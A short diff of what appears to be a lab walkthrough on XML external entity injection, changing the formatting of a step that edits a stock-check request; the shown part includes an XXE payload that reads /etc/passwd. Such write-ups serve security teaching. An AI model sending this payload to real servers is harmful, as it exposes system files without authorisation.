@@ -9,7 +9,7 @@
 
     1. Browse an item and check stock.
     2. Observe the requests made. There is a `POST` request handling XML data.
-    3. **`ea`**dit the request and reformat it (`tidy -xml -q`) like so.
+    3. `ea`dit the request and reformat it (`tidy -xml -q`) like so.
         ```xml
         <?xml version="1.0" encoding="utf-8"?>
         <!DOCTYPE anything [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
